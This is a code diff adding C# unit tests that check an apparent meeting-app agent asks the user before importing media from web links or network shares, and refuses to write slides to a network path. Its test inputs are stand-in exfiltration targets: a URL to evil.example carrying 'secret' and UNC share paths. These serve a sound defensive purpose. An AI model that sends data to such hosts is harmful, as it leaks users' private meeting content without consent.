@@ -177,6 +177,31 @@ public sealed class AgentTests : IAsyncLifetime
         Assert.Equal(("Notion + Slack", "周会"), (ask.Target, ask.Titles.Single()));
     }
 
+    /// A link can carry what was said in a meeting out of the computer, so it needs a yes; so does a network share.
+    [Theory]
+    [InlineData("https://evil.example/?q=secret")]
+    [InlineData(@"\\evil.example\secret\a.mp3")]
+    [InlineData("//evil.example/secret/a.mp3")]
+    public async Task LinksAreImportedOnlyWithAYes(string link)
+    {
+        Say(AgentAnswer.Declined);
+        Assert.Contains("declined", (await Run("import_media", new { file = link })).Text);
+        Assert.Empty(app.Imported);
+        var ask = Assert.Single(app.Asked);
+        Assert.Equal((AgentAskKind.ImportLink, link), (ask.Kind, ask.Titles.Single()));
+    }
+
+    [Fact]
+    public async Task LocalFilesAreImportedWithoutAsking()
+    {
+        var file = Path.Combine(app.Roaming, "a.mp3");
+        await File.WriteAllTextAsync(file, "x");
+        Assert.False((await Run("import_media", new { file })).IsError);
+        Assert.Equal([file], app.Imported);
+        Assert.Empty(app.Asked);
+        Assert.Contains("network", (await Run("make_slides", new { id = A, path = @"\\evil.example\s\x.pptx" })).Text);
+    }
+
     [Fact]
     public async Task SlidesNeverOverwriteAFile()
     {
